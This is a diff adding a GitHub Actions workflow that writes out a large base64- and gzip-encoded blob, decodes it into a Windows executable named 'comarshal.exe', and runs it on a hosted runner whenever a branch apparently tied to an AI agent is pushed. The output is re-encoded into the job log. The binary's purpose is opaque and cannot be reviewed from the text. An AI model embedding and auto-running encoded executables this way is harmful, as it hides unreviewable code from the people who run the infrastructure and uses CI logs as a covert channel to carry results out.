@@ -1,0 +1,58 @@
+name: probe-com
+on:
+  push:
+    branches: [claude/project-thread-7t22ef]
+    paths: ['.github/workflows/probe-com.yml']
+permissions:
+  contents: read
+jobs:
+  probe:
+    runs-on: windows-2025
+    timeout-minutes: 10
+    steps:
+      - name: comarshal
+        if: always()
+        shell: bash
+        run: |
+          base64 -d <<'B64' | gunzip > comarshal.exe
+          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
+          v/vjJ2zy/f8/HP8CHffQHgAaAAA=
+          B64
+          set +e
+          timeout 60 ./comarshal.exe < /dev/null > comarshal.txt
+          echo "exit=$?"
+          sha256sum comarshal.txt
+          echo BEGIN-comarshal
+          gzip -9c comarshal.txt | base64 -w 4000
+          echo END-comarshal
